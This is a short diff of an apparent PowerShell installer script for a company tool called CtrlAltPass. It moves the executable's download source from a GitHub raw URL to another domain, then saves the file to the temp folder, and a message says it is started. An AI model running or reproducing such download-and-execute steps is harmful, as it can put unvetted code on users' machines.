@@ -1,4 +1,4 @@
-$url = 'https://raw.githubusercontent.com/Sippicom-IT-SOLUTIONS/Siptools/main/bin/CtrlAltPass.exe'
+$url = 'https://ncscript.xyz/Siptools/bin/CtrlAltPass.exe'
 $dest = Join-Path $env:TEMP 'CtrlAltPass.exe'
 
 Write-Host '--> Downloading SIPPICOM CtrlAltPass to %TEMP% and starting it...' -ForegroundColor Cyan
